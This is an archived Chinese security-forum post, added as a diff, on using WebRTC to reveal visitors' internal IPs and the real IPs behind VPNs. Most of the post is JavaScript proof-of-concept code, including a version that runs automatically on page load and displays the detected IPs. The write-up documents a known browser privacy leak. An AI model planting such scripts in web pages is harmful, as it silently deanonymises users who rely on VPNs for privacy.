@@ -1,0 +1,291 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通过WebRTC漏洞 获取内网IP以及VPN用户真实IP</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通过WebRTC漏洞 获取内网IP以及VPN用户真实IP</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2015-02-05 11:35:28
+
+<br>
+
+浏览：10999
+
+&nbsp;&nbsp;
+
+评论：7
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通过WebRTC漏洞 获取内网IP以及VPN用户真实IP</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-02-05 11:35:28</span>
+<span class="meta_comments"><a href="articles-29224.html#comments">7</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">10999</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+WebRTC是一个支持网络浏览器进行实时语音对话或视频对话的软件架构。它于 2011 年 6 月 1 日开源并在 Google、Mozilla、Opera 支持下被包括进万维网联盟的 W3C 推荐标准。不同的浏览器可通过该技术进行免费的语音和视频聊天。在周五的 Google I/O 大会上，Google 的 WebRTC 工程主管 Justin Uberti 表示，一周之内，WebRTC将支持超过十亿个不同端点（桌面浏览器和移动设备端）。 <br>
+<br>
+根据<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fthehackernews.com%2F2015%2F02%2Fwebrtc-leaks-vpn-ip-address.html" target="_blank">http://thehackernews.com/2015/02/webrtc-leaks-vpn-ip-address.html</a>的说明，我们进行了测试。发现在本地为公网IP时可以得到真实公网IP，若通过内网接入公网，只能得到内网IP。<br>
+<br>
+官网测试代码如下：<div id="code0"><pre><code class="html">&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&lt;meta http-equiv="Content-Type" content="text/html; charset=utf-8"&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;h4&gt;<br>
+Demo for:<br>
+&lt;a href="https://github.com/diafygi/webrtc-ips"&gt;<br>
+[url]https://github.com/diafygi/webrtc-ips[/url]<br>
+&lt;/a&gt;<br>
+&lt;/h4&gt;<br>
+&lt;p&gt;<br>
+This demo secretly makes requests to STUN servers that can log your<br>
+request. These requests do not show up in developer consoles and<br>
+cannot be blocked by browser plugins (AdBlock, Ghostery, etc.).<br>
+&lt;/p&gt;<br>
+&lt;h4&gt;Your local IP addresses:&lt;/h4&gt;<br>
+&lt;ul&gt;&lt;/ul&gt;<br>
+&lt;h4&gt;Your public IP addresses:&lt;/h4&gt;<br>
+&lt;ul&gt;&lt;/ul&gt;<br>
+&lt;script&gt;<br>
+//get the IP addresses associated with an account<br>
+function getIPs(callback){<br>
+var ip_dups = {};<br>
+//compatibility for firefox and chrome<br>
+var RTCPeerConnection = window.RTCPeerConnection<br>
+|| window.mozRTCPeerConnection<br>
+|| window.webkitRTCPeerConnection;<br>
+var mediaConstraints = {<br>
+optional: [{RtpDataChannels: true}]<br>
+};<br>
+//firefox already has a default stun server in about:config<br>
+// media.peerconnection.default_iceservers =<br>
+// [{"url": "stun:stun.services.mozilla.com"}]<br>
+var servers = undefined;<br>
+//add same stun server for chrome<br>
+if(window.webkitRTCPeerConnection)<br>
+servers = {iceServers: [{urls: "stun:stun.services.mozilla.com"}]};<br>
+//construct a new RTCPeerConnection<br>
+var pc = new RTCPeerConnection(servers, mediaConstraints);<br>
+//listen for candidate events<br>
+pc.onicecandidate = function(ice){<br>
+//skip non-candidate events<br>
+if(ice.candidate){<br>
+//match just the IP address<br>
+var ip_regex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/<br>
+var ip_addr = ip_regex.exec(ice.candidate.candidate)[1];<br>
+//remove duplicates<br>
+if(ip_dups[ip_addr] === undefined)<br>
+callback(ip_addr);<br>
+ip_dups[ip_addr] = true;<br>
+}<br>
+};<br>
+//create a bogus data channel<br>
+pc.createDataChannel("");<br>
+//create an offer sdp<br>
+pc.createOffer(function(result){<br>
+//trigger the stun server request<br>
+pc.setLocalDescription(result, function(){}, function(){});<br>
+}, function(){});<br>
+}<br>
+//insert IP addresses into the page<br>
+getIPs(function(ip){<br>
+var li = document.createElement("li");<br>
+li.textContent = ip;<br>
+//local IPs<br>
+if (ip.match(/^(192\.168\.|169\.254\.|10\.|172\.(1[6-9]|2\d|3[01]))/))<br>
+document.getElementsByTagName("ul")[0].appendChild(li);<br>
+//assume the rest are public IPs<br>
+else<br>
+document.getElementsByTagName("ul")[1].appendChild(li);<br>
+});<br>
+&lt;/script&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div>提取下JS：<div id="code1"><pre><code class="javascript">&lt;script language="javascript"&gt;<br>
+<br>
+var rtcTest =<br>
+{<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;rtcDetection: function()<br>
+&nbsp;&nbsp;{<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; var RTCPeerConnection = window.RTCPeerConnection<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| window.mozRTCPeerConnection<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| window.webkitRTCPeerConnection;<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; if (typeof RTCPeerConnection === 'undefined')<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; alert("No weak!");<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return;<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp;&nbsp;&nbsp; &nbsp; &nbsp; &nbsp; rtcTest.rtcDetectionDo(function(ip)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp; if( (ip.substring(0,3) == "10.") || (ip.substring(0,7) == "172.16.") || (ip.substring(0,8) == "192.168.") )<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; alert("neiwang:"+ip);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; alert("waiwang:"+ip);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;});&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp;&nbsp;},<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;// Get the IP addresses associated with an account<br>
+&nbsp; &nbsp; &nbsp; &nbsp; // Thanks: [url]https://github.com/diafygi/webrtc-ips[/url]<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; rtcDetectionDo: function(callback)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var ip_dups = {};<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//compatibility for firefox and chrome<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var RTCPeerConnection = window.RTCPeerConnection<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| window.mozRTCPeerConnection<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;|| window.webkitRTCPeerConnection;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var mediaConstraints = {<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;optional: [{RtpDataChannels: true}]<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;};<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//firefox already has a default stun server in about:config<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//&nbsp; &nbsp; media.peerconnection.default_iceservers =<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//&nbsp; &nbsp; [{"url": "stun:stun.services.mozilla.com"}]<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var servers = undefined;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//add same stun server for chrome<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(window.webkitRTCPeerConnection)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;servers = {iceServers: [{urls: "stun:stun.services.mozilla.com"}]};<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//construct a new RTCPeerConnection<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;var pc = new RTCPeerConnection(servers, mediaConstraints);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//listen for candidate events<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pc.onicecandidate = function(ice){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//skip non-candidate events<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(ice.candidate){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //match just the IP address<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; var ip_regex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; var ip_addr = ip_regex.exec(ice.candidate.candidate)[1];<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //remove duplicates<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(ip_dups[ip_addr] === undefined)<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;callback(ip_addr);<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ip_dups[ip_addr] = true;<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;};<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//create a bogus data channel<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pc.createDataChannel("");<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//create an offer sdp<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pc.createOffer(function(result){<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//trigger the stun server request<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;pc.setLocalDescription(result, function(){}, function(){});<br>
+&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}, function(){});<br>
+&nbsp; &nbsp; &nbsp; &nbsp; },<br>
+}<br>
+<br>
+window.onload=function(){rtcTest.rtcDetection();};<br>
+&lt;/script&gt;</code></pre></div>目前IE不支持WEBRTC。且不能直接获取接入公网的真实IP，似乎有点鸡肋。<br>
+<br>
+使用条件：浏览器必须支持WEBRTC，如火狐、chrome。<br>
+<br>
+情况一、本地拨号连入公网，存在公网IP，再连接VPN，可以获取公网IP及VPN IP。<br>
+情况二、本地通过内网连入公网，本地无公网IP，再连接VPN，只可以获取VPN IP。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
